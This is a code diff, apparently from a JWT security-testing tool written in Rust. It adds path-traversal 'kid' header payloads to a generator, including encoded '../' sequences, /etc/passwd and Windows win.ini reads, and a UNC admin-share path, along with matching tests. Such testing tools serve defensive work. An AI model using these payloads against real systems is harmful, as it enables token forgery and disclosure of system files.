@@ -416,8 +416,12 @@ pub fn generate_kid_traversal_payload(token: &str) -> Result<Vec<String>> {
         ("/dev/null", b""),
         ("../../../../../../dev/null", b""),
         ("..\\..\\..\\..\\..\\dev\\null", b""),
+        ("..%2f..%2f..%2f..%2fdev/null", b""),
+        ("..%252f..%252f..%252fdev/null", b""),
         ("file:///dev/null", b""),
         ("/var/empty/null", b""),
+        ("C:\\Windows\\win.ini", b""),
+        ("\\\\127.0.0.1\\C$\\Windows\\win.ini", b""),
         // Plain read-attempts — sig won't verify but exposes path-traversal/LFI behavior
         ("../../../../../../etc/passwd", b""),
         ("/etc/passwd", b""),
@@ -2858,6 +2862,8 @@ mod tests {
             .collect();
         assert!(kids.iter().any(|k| k == "/dev/null"));
         assert!(kids.iter().any(|k| k.contains("etc/passwd")));
+        assert!(kids.iter().any(|k| k.contains("%252f")));
+        assert!(kids.iter().any(|k| k.contains("Windows")));
     }
 
     #[test]
